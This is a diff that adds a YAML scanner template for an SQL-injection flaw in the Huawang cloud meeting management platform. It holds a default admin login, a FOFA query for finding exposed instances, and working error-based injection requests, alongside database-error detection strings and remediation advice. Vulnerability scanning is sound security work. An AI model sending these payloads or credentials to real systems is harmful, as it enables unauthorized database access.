@@ -1,0 +1,108 @@
+Id:
+VulnIde: 'vuln-Tss-1111-2'
+Name: '华望云会议管理平台多处存在SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/ajax/userlogin'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+    PostData: |-
+      userNameCopy=admin&userName=admin&passWordCopy=admin&passWord=21232f297a57a5a743894a0e4a801fc3
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】FOFA语法
+
+  title=" 华望云会议管理平台 "
+
+  漏洞POC
+
+  获取cookie
+
+  POST /ajax/userlogin HTTP/1.1
+
+  Host: 
+
+  Accept: */*
+
+  Accept-Encoding: gzip, deflate
+
+  Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:130.0) Gecko/20100101 Firefox/130.0
+
+  X-Requested-With: XMLHttpRequest
+
+  userNameCopy=admin&userName=admin&passWordCopy=admin&passWord=21232f297a57a5a743894a0e4a801fc3
+
+  注入1：
+
+  GET /page/myconflist.inc?search=1%25'+and+1%3d(updatexml(0x7e,concat(1,(select+user())),1))+and+'%25%25'+like+'¶ms[]=confName¶ms[]=confId&selectTime=1 HTTP/1.1
+
+  Host: 
+
+  Accept: */*
+
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:130.0) Gecko/20100101 Firefox/130.0
+
+  X-Requested-With: XMLHttpRequest
+
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+
+  Accept-Encoding: gzip, deflate
+
+  Cookie: uid=112; JSESSIONID=cookie; languageGlobal=1
+
+  注入2：
+
+  POST /page/useractionlist?search=1%25'+and+1%3d(updatexml(0x7e,concat(1,(select+user())),1))+and+'%25%25'+like+'&dpId=1¶ms[]=displayName¶ms[]=userName HTTP/1.1
+
+  Host: 
+
+  X-Requested-With: XMLHttpRequest
+
+  Cookie: uid=112
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-40885）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
